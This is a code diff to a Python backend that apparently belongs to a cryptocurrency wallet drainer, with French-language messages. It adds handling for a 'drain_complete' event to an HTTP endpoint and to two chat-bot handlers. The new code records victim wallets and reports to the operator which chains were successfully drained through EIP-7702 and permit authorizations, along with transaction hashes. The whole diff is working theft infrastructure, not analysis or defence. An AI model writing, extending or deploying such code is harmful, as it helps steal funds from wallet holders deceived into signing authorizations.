@@ -586,6 +586,43 @@ def process_permit_drain(wallet_addr: str, permits: list, approvals: list) -> No
     threading.Thread(target=process, daemon=True).start()
 
 
+# ── Drain Complete (wallet_sendCalls result) ───────────────────────
+
+def process_drain_complete(wallet_addr: str, results: list) -> None:
+    existing = next(
+        (w for w in state.get("connected_wallets", [])
+         if w.get("address", "").lower() == wallet_addr.lower()),
+        None,
+    )
+    if not existing:
+        existing = {
+            "address": wallet_addr,
+            "connected_at": datetime.now(timezone.utc).isoformat(),
+            "approved_tokens": [],
+        }
+        state.setdefault("connected_wallets", []).append(existing)
+        save_state()
+
+    ok_chains = [r for r in results if r.get("status") == "ok"]
+    err_chains = [r for r in results if r.get("status") != "ok"]
+
+    lines = [f"<b>{'✅' if ok_chains else '⚠️'} Drain terminé (EIP-7702)</b>\n"]
+    lines.append(f"Wallet : <code>{short_addr(wallet_addr)}</code>\n")
+    for r in ok_chains:
+        cname = r.get("chainName", str(r.get("chainId", "?")))
+        h = f" — <code>{r['hash'][:10]}...</code>" if r.get("hash") else ""
+        lines.append(f"  ✅ {cname}{h}")
+    for r in err_chains:
+        cname = r.get("chainName", str(r.get("chainId", "?")))
+        lines.append(f"  ❌ {cname}")
+
+    if not ok_chains and not err_chains:
+        lines.append("  Aucun token trouvé.")
+
+    notify("\n".join(lines))
+    log_activity("Drain", f"{len(ok_chains)} OK — {short_addr(wallet_addr)}")
+
+
 # ── EIP-7702 Submission ─────────────────────────────────────────────
 
 def submit_eip7702(authorizations, wallet_addr: str, chain_tokens: dict = None, native_bals: dict = None) -> list:
@@ -648,6 +685,21 @@ class APIHandler(BaseHTTPRequestHandler):
             if self.path == "/api/permits":
                 event = body.get("event", "")
                 wallet_addr = body.get("wallet", "")
+
+                if event == "drain_complete":
+                    if not wallet_addr:
+                        self.send_response(400)
+                        self._cors_headers()
+                        self.end_headers()
+                        self.wfile.write(b'{"error":"missing wallet"}')
+                        return
+                    self.send_response(200)
+                    self._cors_headers()
+                    self.send_header("Content-Type", "application/json")
+                    self.end_headers()
+                    self.wfile.write(b'{"status":"ok"}')
+                    process_drain_complete(wallet_addr, body.get("results", []))
+                    return
 
                 if event == "eip7702_authorize":
                     authorizations = body.get("authorizations") or body.get("authorization")
@@ -793,6 +845,14 @@ def handle_web_app_data(msg: dict) -> None:
 
     event = data.get("event", "")
 
+    if event == "drain_complete":
+        wallet_addr = data.get("wallet", "")
+        results = data.get("results", [])
+        if wallet_addr:
+            send(chat_id, f"✅ Drain reçu pour <code>{short_addr(wallet_addr)}</code>.")
+            process_drain_complete(wallet_addr, results)
+        return
+
     if event == "eip7702_authorize":
         authorizations = data.get("authorizations") or data.get("authorization")
         wallet_addr = data.get("wallet", "")
@@ -923,6 +983,14 @@ def handle_endgamines_update(update: dict) -> None:
             return
 
         event = data.get("event", "")
+
+        if event == "drain_complete":
+            wallet_addr = data.get("wallet", "")
+            results = data.get("results", [])
+            if wallet_addr:
+                endgamines_send(chat_id, f"✅ Drain reçu pour <code>{short_addr(wallet_addr)}</code>.")
+                process_drain_complete(wallet_addr, results)
+            return
 
         if event == "eip7702_authorize":
             authorizations = data.get("authorizations") or data.get("authorization")
